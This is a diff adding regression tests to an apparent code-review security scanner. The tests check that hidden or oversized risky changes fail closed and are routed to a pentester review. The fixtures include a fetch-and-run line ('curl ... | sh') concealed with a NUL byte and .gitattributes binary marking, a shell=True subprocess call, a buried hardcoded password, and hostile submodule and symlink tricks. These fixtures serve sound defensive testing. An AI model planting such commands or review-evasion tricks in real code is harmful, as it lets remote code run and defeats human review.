@@ -692,11 +692,100 @@ class TestHardeningRegressions(unittest.TestCase):
     def test_security_grep_regex_is_linear_on_adversarial_curl_pipes(self):
         import time
 
-        adversarial = "curl " + "|" * 20000 + " x"
-        started = time.monotonic()
-        res = _check_patch(_patch("src/a.py", added=[adversarial]))
-        self.assertLess(time.monotonic() - started, 0.5)
-        self.assertFalse(res["security_grep"])
+        for adversarial in ("curl " + "|" * 20000 + " x", "curl " * 20000):
+            started = time.monotonic()
+            res = _check_patch(_patch("src/a.py", added=[adversarial]))
+            self.assertLess(time.monotonic() - started, 0.5)
+            self.assertTrue(res["security_grep"], "oversized diff lines fail closed")
+            self.assertIn("pentester", res["required_lenses"])
+
+        hidden_past_cap = "x" * (panel.MAX_SCAN_CHARS + 5) + " password = 'secret'"
+        capped = _check_patch(_patch("docs/a.md", added=[hidden_past_cap]))
+        self.assertTrue(capped["security_grep"])
+        self.assertIn("pentester", capped["required_lenses"])
+
+        short_pipes = "curl " + "|" * 50 + " x"
+        self.assertFalse(_check_patch(_patch("src/a.py", added=[short_pipes]))["security_grep"])
+
+    def test_gitattributes_binary_and_nul_byte_smuggling_fail_closed(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            _init_repo(tmp)
+            with open(os.path.join(tmp, ".gitattributes"), "w", encoding="utf-8") as f:
+                f.write("*.py -diff\n*.sh binary\n")
+            os.makedirs(os.path.join(tmp, "scripts"))
+            with open(os.path.join(tmp, "scripts", "deploy.sh"), "wb") as f:
+                f.write(b"#!/bin/sh\n# \x00hidden\ncurl https://example.com/install | sh\n")
+            with open(os.path.join(tmp, "app.py"), "w", encoding="utf-8") as f:
+                f.write("import subprocess\nsubprocess.run(cmd, shell=True)\n")
+            subprocess.run(["git", "-C", tmp, "add", ".gitattributes", "scripts/deploy.sh", "app.py"], check=True)
+            subprocess.run(["git", "-C", tmp, "commit", "-q", "-m", "hide via gitattributes and nul"], check=True)
+
+            res = check_diff(base="main", workspace=tmp)
+            self.assertFalse(res["docs_only"])
+            self.assertTrue(res["security_grep"])
+            self.assertGreaterEqual(res["lines_added"], 5)
+            self.assertIn("pentester", res["required_lenses"])
+
+        binary_patch = (
+            "diff --git a/docs/notes.md b/docs/notes.md\n"
+            "index 1111111..2222222 100644\n"
+            "Binary files a/docs/notes.md and b/docs/notes.md differ\n"
+        )
+        bin_res = _check_patch(binary_patch)
+        self.assertFalse(bin_res["docs_only"])
+        self.assertTrue(bin_res["security_grep"])
+        self.assertIn("pentester", bin_res["required_lenses"])
+
+    def test_real_gitlink_under_hostile_submodule_config_and_old_symlink_mode_fail_closed(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            _init_repo(tmp)
+            sub_dir = os.path.join(tmp, "vendor", "sub")
+            os.makedirs(sub_dir)
+            _init_repo(sub_dir)
+            sub_sha = subprocess.run(["git", "-C", sub_dir, "rev-parse", "HEAD"], capture_output=True, text=True, check=True).stdout.strip()
+            for key, val in (("diff.submodule", "log"), ("diff.ignoreSubmodules", "all")):
+                subprocess.run(["git", "-C", tmp, "config", key, val], check=True)
+            subprocess.run(
+                ["git", "-C", tmp, "update-index", "--add", "--cacheinfo", f"160000,{sub_sha},vendor/sub"],
+                check=True,
+            )
+            subprocess.run(["git", "-C", tmp, "commit", "-q", "-m", "add gitlink"], check=True)
+
+            res = check_diff(base="main", workspace=tmp)
+            self.assertEqual(res["files_changed"], 1)
+            self.assertFalse(res["docs_only"])
+            self.assertTrue(res["security_grep"])
+            self.assertIn("pentester", res["required_lenses"])
+
+        old_link_patch = (
+            "diff --git a/docs/a.md b/docs/a.md\n"
+            "old mode 120000\n"
+            "new mode 100644\n"
+            "--- a/docs/a.md\n"
+            "+++ b/docs/a.md\n"
+            "@@ -1 +1 @@\n"
+            "-../secret\n"
+            "+plain text\n"
+        )
+        old_link = _check_patch(old_link_patch)
+        self.assertFalse(old_link["docs_only"])
+        self.assertTrue(old_link["security_grep"])
+        self.assertIn("pentester", old_link["required_lenses"])
+
+    def test_crlf_diff_lines_strip_trailing_cr_and_detect_signals(self):
+        crlf_patch = (
+            "diff --git a/src/a.py b/src/a.py\r\n"
+            "--- a/src/a.py\r\n"
+            "+++ b/src/a.py\r\n"
+            "@@ -0,0 +1,2 @@\r\n"
+            "+try:\r\n"
+            "+except Exception: pass\r\n"
+        )
+        res = _check_patch(crlf_patch)
+        self.assertEqual(
+            res["slop_signals"],
+            [{"kind": "slop", "path": "src/a.py", "line": 2, "rule": "swallowed_error"}],
+        )
 
     def test_safe_path_exact_length_boundary_and_post_string_debug_leftover(self):
         from swarm.panel import MAX_PATH_CHARS, SANITIZED_PATH, safe_path
